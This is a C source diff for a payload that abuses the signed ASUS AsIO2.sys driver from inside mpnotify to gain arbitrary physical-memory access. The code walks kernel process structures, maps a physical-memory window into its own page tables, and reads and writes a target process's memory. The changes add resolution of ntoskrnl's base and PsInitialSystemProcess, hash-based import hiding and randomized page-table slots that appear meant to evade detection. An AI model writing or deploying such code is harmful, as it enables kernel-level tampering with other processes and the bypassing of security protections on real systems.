@@ -8,19 +8,19 @@
  * Reproduces the observed ARTIC payload behavior:
  *   1. Named mutex "Local\IgniteRobRunPhysicalMap" — STATUS_OBJECT_NAME_
  *      COLLISION (183) treated as "already running" (cf. sub_1800551E8).
- *   2. Uses a duplicated \??\Asusgio2 handle (the signed ASUS AsIO2.sys device).
+ *   2. Opens \??\Asusgio2 from inside mpnotify (the signed ASUS AsIO2.sys device).
  *   3. Bootstraps kernel state with ARTIC's low-stub [0, 0x90000) System-CR3
  *      discovery, validates PsInitialSystemProcess and System's DTB, then walks
  *      ActiveProcessLinks for the host (by pid) and target (by name), recording
  *      EPROCESS/base/CR3 like the recovered global record.
  *   4. Installs a 1:1 physical-memory identity window into its own page
- *      tables (free PML4 slot <- PML4E 0x17, 256 PDPTEs (j<<30)|0x87 at
- *      physical 0), then reads/writes physical memory with no IOCTL.
+ *      tables (randomized free PML4 slot and starting PDPT index, PML4E 0x17),
+ *      then reads/writes physical memory with no IOCTL.
  *   5. Reads and writes the target's memory through the engine (CR3 walk +
  *      physical access) and reports everything in the params block.
  *
- * Build: no CRT, no imports — ntdll is located through the host PEB and
- * exports are resolved by FNV-1a name hash (ARTIC style).
+ * Build: static SDL2/MSVC runtime. ntdll is located through the host PEB and
+ * its exports are resolved by FNV-1a name hash (ARTIC style).
  */
 #include <stdint.h>
 #include <intrin.h>
@@ -47,12 +47,19 @@ typedef NTSTATUS    (*fn_NtOpenFile)(u64* handle, u32 access, void* attr, u32* i
 typedef NTSTATUS    (*fn_NtDeviceIoControlFile)(u64 handle, void* event, void* apcRoutine,
                                                 void* apcCtx, u32* iosb, u32 code,
                                                 void* in, u32 inlen, void* out, u32 outlen);
+typedef NTSTATUS    (*fn_NtReadFile)(u64 handle, void* event, void* apcRoutine,
+                                     void* apcCtx, u64* iosb, void* buf, u32 len,
+                                     BIGINT* offset, void* key);
+typedef NTSTATUS    (*fn_NtQuerySystemInformation)(u32 info_class, void* info,
+                                                   u32 info_len, u32* return_len);
 typedef NTSTATUS    (*fn_NtClose)(u64 handle);
 
 static fn_RtlInitUnicodeString  p_RtlInitUnicodeString;
 static fn_NtCreateMutant        p_NtCreateMutant;
 static fn_NtOpenFile            p_NtOpenFile;
 static fn_NtDeviceIoControlFile p_NtDeviceIoControlFile;
+static fn_NtReadFile            p_NtReadFile;
+static fn_NtQuerySystemInformation p_NtQuerySystemInformation;
 static fn_NtClose               p_NtClose;
 typedef long        (*fn_RtlAddVectoredExceptionHandler)(u32 first, void* handler);
 static fn_RtlAddVectoredExceptionHandler p_RtlAddVEH;
@@ -267,6 +274,160 @@ static u64 pe_export_by_hash_d(u64 image_base, u64 hash, int depth) {
         }
     }
     return 0;
+}
+
+static int native_read_at(u64 file, u64 offset, void* buf, u32 len) {
+    BIGINT bo;
+    bo.LowPart = (u32)offset;
+    bo.HighPart = (long long)(offset >> 32);
+    u64 iosb[2] = { 0, 0 };
+    NTSTATUS st = p_NtReadFile(file, 0, 0, 0, iosb, buf, len, &bo, 0);
+    return st >= 0 && iosb[1] == len;
+}
+
+static int module_entry_is_ntoskrnl(const u8* entry) {
+    static const char want[] = "ntoskrnl.exe";
+    u16 off = *(const u16*)(entry + 30);
+    if (off >= 256)
+        return 0;
+    const char* name = (const char*)(entry + 32 + off);
+    unsigned i = 0;
+    for (; want[i]; i++) {
+        if (off + i >= 256 || name[i] == 0)
+            return 0;
+        char c = name[i];
+        if (c >= 'A' && c <= 'Z') c = (char)(c + 32);
+        if (c != want[i])
+            return 0;
+    }
+    return off + i >= 256 || name[i] == 0;
+}
+
+static int resolve_psi_rva_from_disk(u32* rva_out) {
+    __declspec(align(64)) static u8 hdr[0x1000];
+    __declspec(align(64)) static u8 exports[0x100000];
+    static const u16 path[] = L"\\??\\C:\\Windows\\System32\\ntoskrnl.exe";
+    UNICODE_STRING64 un;
+    un.pad = 0;
+    p_RtlInitUnicodeString(&un, path);
+    OBJATTR64 oa;
+    mem_set(&oa, 0, sizeof(oa));
+    oa.Length = 0x30;
+    oa.Attributes = 0x40;
+    oa.ObjectName = (u64)&un;
+    u32 open_iosb[2] = { 0, 0 };
+    u64 file = 0;
+    NTSTATUS st = p_NtOpenFile(&file, 0x00120089u, &oa, open_iosb,
+                               1, 0x60);
+    if (st < 0 || file == 0)
+        return 0;
+
+    int ok = 0;
+    if (!native_read_at(file, 0, hdr, sizeof(hdr)) || hdr[0] != 'M' ||
+        hdr[1] != 'Z')
+        goto done;
+    u32 e_lfanew = *(u32*)(hdr + 0x3C);
+    if (e_lfanew + 0x108 > sizeof(hdr))
+        goto done;
+    u8* nth = hdr + e_lfanew;
+    if (*(u32*)nth != 0x00004550u || *(u16*)(nth + 0x18) != 0x20B)
+        goto done;
+
+    u16 nsec = *(u16*)(nth + 6);
+    u16 opt_size = *(u16*)(nth + 0x14);
+    u8* opt = nth + 0x18;
+    u8* sec = opt + opt_size;
+    if (sec + (u64)nsec * 40 > hdr + sizeof(hdr))
+        goto done;
+    u32 exp_rva = *(u32*)(opt + 0x70);
+    u32 exp_size = *(u32*)(opt + 0x74);
+    if (!exp_rva || exp_size < 23 || exp_size > sizeof(exports))
+        goto done;
+
+    u64 exp_off = 0;
+    for (u16 i = 0; i < nsec; i++, sec += 40) {
+        u32 va = *(u32*)(sec + 12);
+        u32 raw_size = *(u32*)(sec + 16);
+        u32 raw = *(u32*)(sec + 20);
+        u64 delta = (u64)exp_rva - va;
+        if (exp_rva >= va && delta < raw_size &&
+            delta + exp_size <= raw_size) {
+            exp_off = (u64)raw + delta;
+            break;
+        }
+    }
+    if (!exp_off || !native_read_at(file, exp_off, exports, exp_size))
+        goto done;
+
+    u32 num_funcs = *(u32*)(exports + 20);
+    u32 num_names = *(u32*)(exports + 24);
+    u32 funcs_rva = *(u32*)(exports + 28);
+    u32 names_rva = *(u32*)(exports + 32);
+    u32 ords_rva = *(u32*)(exports + 36);
+    if (!num_funcs || !num_names || funcs_rva < exp_rva ||
+        names_rva < exp_rva || ords_rva < exp_rva)
+        goto done;
+    u32 funcs_off = funcs_rva - exp_rva;
+    u32 names_off = names_rva - exp_rva;
+    u32 ords_off = ords_rva - exp_rva;
+    if (funcs_off > exp_size || num_funcs > (exp_size - funcs_off) / 4 ||
+        names_off > exp_size || num_names > (exp_size - names_off) / 4 ||
+        ords_off > exp_size || num_names > (exp_size - ords_off) / 2)
+        goto done;
+
+    static const char want[] = "PsInitialSystemProcess";
+    for (u32 i = 0; i < num_names; i++) {
+        u32 name_rva = *(u32*)(exports + names_off + 4 * i);
+        if (name_rva < exp_rva || name_rva - exp_rva > exp_size - sizeof(want))
+            continue;
+        const char* name = (const char*)(exports + name_rva - exp_rva);
+        if (mem_cmp(name, want, sizeof(want)) != 0)
+            continue;
+        u16 ord = *(u16*)(exports + ords_off + 2 * i);
+        if (ord >= num_funcs)
+            goto done;
+        u32 fn = *(u32*)(exports + funcs_off + 4 * ord);
+        if (fn >= exp_rva && fn < exp_rva + exp_size)
+            goto done;
+        *rva_out = fn;
+        ok = 1;
+        break;
+    }
+
+done:
+    p_NtClose(file);
+    return ok;
+}
+
+static int resolve_ntdata_payload(robrun_params* prm) {
+    __declspec(align(64)) static u8 modules[0x100000];
+    u32 needed = 0;
+    p_NtQuerySystemInformation(0x0B, 0, 0, &needed);
+    if (!needed || needed > sizeof(modules))
+        return 0;
+    NTSTATUS st = p_NtQuerySystemInformation(0x0B, modules, needed, &needed);
+    if (st < 0 || needed > sizeof(modules) || needed < 8)
+        return 0;
+
+    u64 nt_base = 0;
+    u32 count = *(u32*)modules;
+    u8* entry = modules + 8;
+    for (u32 i = 0; i < count && entry + 288 <= modules + needed;
+         i++, entry += 288) {
+        if (module_entry_is_ntoskrnl(entry)) {
+            nt_base = *(u64*)(entry + 8);
+            break;
+        }
+    }
+    if (!nt_base || (nt_base >> 48) != 0xFFFF)
+        return 0;
+
+    u32 psi_rva = 0;
+    if (!resolve_psi_rva_from_disk(&psi_rva))
+        return 0;
+    prm->nt_base = nt_base;
+    prm->psi_rva = psi_rva;
+    return 1;
 }
 
 /* ---- engine ops backed by \\.\Asusgio2 ---- */
@@ -1236,6 +1397,9 @@ static void payload_body(robrun_params* prm) {
     p_NtCreateMutant        = (fn_NtCreateMutant)pe_export_by_hash(ntdll, fnv1a_lower("NtCreateMutant"));
     p_NtOpenFile            = (fn_NtOpenFile)pe_export_by_hash(ntdll, fnv1a_lower("NtOpenFile"));
     p_NtDeviceIoControlFile = (fn_NtDeviceIoControlFile)pe_export_by_hash(ntdll, fnv1a_lower("NtDeviceIoControlFile"));
+    p_NtReadFile            = (fn_NtReadFile)pe_export_by_hash(ntdll, fnv1a_lower("NtReadFile"));
+    p_NtQuerySystemInformation = (fn_NtQuerySystemInformation)
+        pe_export_by_hash(ntdll, fnv1a_lower("NtQuerySystemInformation"));
     p_NtClose               = (fn_NtClose)pe_export_by_hash(ntdll, fnv1a_lower("NtClose"));
     if (g_prm) {  /* debug: resolved pointers (low dwords) */
         u8* dbg = (u8*)g_prm->out_pattern;
@@ -1249,7 +1413,8 @@ static void payload_body(robrun_params* prm) {
         v = (u32)ntdll;                       mem_copy(dbg + 20, &v, 4);
     }
     if (!p_RtlInitUnicodeString || !p_NtCreateMutant || !p_NtOpenFile ||
-        !p_NtDeviceIoControlFile || !p_NtClose) {
+        !p_NtDeviceIoControlFile || !p_NtReadFile ||
+        !p_NtQuerySystemInformation || !p_NtClose) {
         payload_fail(prm, ROBRUN_STATUS_NO_DEVICE);
         return;
     }
@@ -1258,6 +1423,11 @@ static void payload_body(robrun_params* prm) {
     if (p_RtlAddVEH)
         p_RtlAddVEH(1, veh_crash_logger);
     prm->out_status = 109;
+    if (!resolve_ntdata_payload(prm)) {
+        payload_fail(prm, ROBRUN_STATUS_NO_SELF);
+        return;
+    }
+    prm->out_status = 112;
 
     /* 2. single-instance mutex "Local\IgniteRobRunPhysicalMap" */
     {
@@ -1286,11 +1456,8 @@ static void payload_body(robrun_params* prm) {
     }
     prm->out_status = 110;
 
-    /* 3. use the loader-duplicated device handle; legacy params may still
-       require a local open (GENERIC_READ|WRITE|SYNCHRONIZE) */
-    if (prm->device_handle) {
-        g_device = prm->device_handle;
-    } else {
+    /* 3. open \??\Asusgio2 from inside mpnotify (ARTIC's caller-gate path) */
+    {
         static const u16 dev[] = { '\\','?','?','\\','A','s','u','s','g','i','o','2', 0 };
         UNICODE_STRING64 un;
         mem_set(&un, 0, sizeof(un));
